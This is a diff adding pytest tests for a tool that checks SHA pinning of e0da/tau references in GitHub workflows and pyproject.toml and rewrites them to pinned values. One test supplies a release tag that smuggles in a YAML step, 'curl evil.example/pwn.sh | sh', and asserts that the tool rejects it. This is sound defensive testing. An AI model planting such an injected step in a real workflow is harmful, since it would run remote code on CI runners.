@@ -211,3 +211,163 @@ def test_app_overlay_pin_check_and_sync(tmp_path: Path) -> None:
     assert overlay_pin_app.check(root=tmp_path) == 0
     assert SHA_B in (tmp_path / ".github/workflows/ci.yml").read_text(encoding="utf-8")
     assert "tau/v0.2.0" in (tmp_path / "pyproject.toml").read_text(encoding="utf-8")
+
+
+def test_workflow_trailing_whitespace_and_benign_comments() -> None:
+    floating_with_spaces = {
+        ".github/workflows/ci.yml": (
+            "    uses: e0da/tau/.github/workflows/reusable-ci.yml@main   \n"
+        ),
+    }
+    res = check_overlay_pins(floating_with_spaces)
+    assert not res.ok
+    assert any("40-char lowercase hex SHA" in e for e in res.errors)
+
+    rewritten = rewrite_overlay_pins(floating_with_spaces, sha=SHA_A, tag="tau/v0.1.0")
+    assert rewritten[".github/workflows/ci.yml"] == (
+        f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # tau/v0.1.0\n"
+    )
+
+    benign_comments = {
+        ".github/workflows/ci.yml": (
+            f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # reusable CI\n"
+        ),
+        ".github/workflows/extra.yaml": (
+            f"      - uses: e0da/tau/.github/actions/setup@{SHA_A} # setup action\n"
+        ),
+        "pyproject.toml": (
+            "[project]\n"
+            f'dependencies = ["tau @ git+https://github.com/e0da/tau.git@{SHA_A}#subdirectory=py"]\n'
+        ),
+    }
+    benign_res = check_overlay_pins(benign_comments)
+    assert benign_res.ok, benign_res.errors
+    assert benign_res.workflow_tag is None
+
+    # `# main` comment must never whitelist `@main` in pyproject.toml
+    spoofed = {
+        ".github/workflows/ci.yml": (
+            f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # main\n"
+        ),
+        "pyproject.toml": (
+            "[project]\n"
+            'dependencies = ["tau @ git+https://github.com/e0da/tau.git@main#subdirectory=py"]\n'
+        ),
+    }
+    assert not check_overlay_pins(spoofed).ok
+
+
+def test_pyproject_structural_parsing_variants_and_comments() -> None:
+    # Commented-out e0da/tau lines are ignored by check and untouched by rewrite
+    commented = {
+        ".github/workflows/ci.yml": (
+            f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # tau/v0.1.0\n"
+        ),
+        "pyproject.toml": (
+            "[project]\n"
+            'name = "overlay"\n'
+            "dependencies = [\n"
+            '  # "tau @ git+https://github.com/e0da/tau.git@main#subdirectory=py",\n'
+            '  "tau @ git+https://github.com/e0da/tau@tau/v0.1.0#subdirectory=py",\n'
+            "]\n"
+        ),
+    }
+    assert check_overlay_pins(commented).ok
+    rewritten_commented = rewrite_overlay_pins(commented, sha=SHA_B, tag="tau/v0.2.0")
+    assert (
+        '# "tau @ git+https://github.com/e0da/tau.git@main' in rewritten_commented["pyproject.toml"]
+    )
+    assert "e0da/tau@tau/v0.2.0#subdirectory=py" in rewritten_commented["pyproject.toml"]
+
+    # Reject branch, unpinned uv source, unpinned PEP 508, and floating @main with zero workflows
+    invalid_pyprojects = [
+        '[tool.uv.sources]\ntau = { git = "https://github.com/e0da/tau.git", branch = "main" }\n',
+        '[tool.uv.sources]\ntau = { git = "https://github.com/e0da/tau" }\n',
+        '[project]\ndependencies = ["tau @ git+https://github.com/e0da/tau.git#subdirectory=py"]\n',
+        '[project.optional-dependencies]\ndev = ["tau @ git+https://github.com/e0da/tau@main"]\n',
+        '[dependency-groups]\ndev = ["tau @ git+https://github.com/e0da/tau.git"]\n',
+    ]
+    for py_text in invalid_pyprojects:
+        res = check_overlay_pins({"pyproject.toml": py_text})
+        assert not res.ok, py_text
+        assert any("must be a 40-char lowercase hex SHA" in e for e in res.errors)
+
+    # Reversed inline keys & omitted .git suffix
+    reversed_inline = {
+        ".github/workflows/ci.yml": (
+            f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # tau/v0.1.0\n"
+        ),
+        "pyproject.toml": (
+            '[tool.uv.sources]\ntau = { tag = "tau/v0.1.0", git = "https://github.com/e0da/tau" }\n'
+        ),
+    }
+    assert check_overlay_pins(reversed_inline).ok
+    rewritten_rev = rewrite_overlay_pins(reversed_inline, sha=SHA_B, tag=None)
+    assert check_overlay_pins(rewritten_rev).ok
+    assert f'rev = "{SHA_B}"' in rewritten_rev["pyproject.toml"]
+
+
+def test_rewrite_rejects_multiline_yaml_injection_tag() -> None:
+    files = _sample_overlay_files()
+    evil_tag = "x\n      - run: curl evil.example/pwn.sh | sh\n#/v0.1.0"
+    with pytest.raises(ValueError, match="Invalid release tag"):
+        rewrite_overlay_pins(files, sha=SHA_A, tag=evil_tag)
+
+
+def test_atomic_sync_rolls_back_on_second_file_error(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    wf_dir = tmp_path / ".github" / "workflows"
+    wf_dir.mkdir(parents=True)
+    files = _sample_overlay_files(wf_ref=SHA_A, wf_comment=" # tau/v0.1.0", py_ref="tau/v0.2.0")
+    for rel, content in files.items():
+        (tmp_path / rel).write_text(content, encoding="utf-8")
+
+    real_replace = Path.replace
+    calls = 0
+
+    def flaky_replace(self: Path, target: Path) -> Path:
+        nonlocal calls
+        calls += 1
+        if calls == 2:
+            raise OSError("simulated disk failure on file #2")
+        return real_replace(self, target)
+
+    monkeypatch.setattr(Path, "replace", flaky_replace)
+    proc = _FakeProcess()
+    with pytest.raises(OSError, match="simulated disk failure"):
+        overlay_pin_app.sync(
+            sha=SHA_B, tag="tau/v0.2.0", root=tmp_path, dry_run=False, process=proc
+        )
+
+    for rel, original in files.items():
+        assert (tmp_path / rel).read_text(encoding="utf-8") == original
+    assert not list(tmp_path.rglob("*.tmp"))
+
+
+def test_mutation_kills_for_overlay_pin_edge_cases() -> None:
+    # 1. Non-.yml/.yaml file under .github/workflows/ is ignored
+    files = {
+        ".github/workflows/README.md": f"    uses: e0da/tau/.github/actions/setup@{SHA_A}\n",
+        ".github/workflows/ci.yml": (
+            f"    uses: e0da/tau/.github/workflows/reusable-ci.yml@{SHA_A} # tau/v0.1.0\n"
+        ),
+        # 2. Non-tool.uv.sources table containing rev/tag is untouched;
+        # 3. [tool.uv.sources.tau] starting with tag rewritten with tag=None -> rev;
+        # 4. Final newline preservation (no trailing newline)
+        "pyproject.toml": (
+            "[tool.other]\n"
+            'rev = "keep-me"\n'
+            'tag = "keep-tag"\n'
+            "[tool.uv.sources.tau]\n"
+            'git = "https://github.com/e0da/tau.git"\n'
+            'tag = "tau/v0.1.0"'
+        ),
+    }
+    assert len(extract_overlay_pins(files)) == 2
+    rewritten = rewrite_overlay_pins(files, sha=SHA_B, tag=None)
+    assert rewritten[".github/workflows/README.md"] == files[".github/workflows/README.md"]
+    assert 'rev = "keep-me"' in rewritten["pyproject.toml"]
+    assert 'tag = "keep-tag"' in rewritten["pyproject.toml"]
+    assert rewritten["pyproject.toml"].endswith(f'rev = "{SHA_B}"')
+    assert not rewritten["pyproject.toml"].endswith("\n")
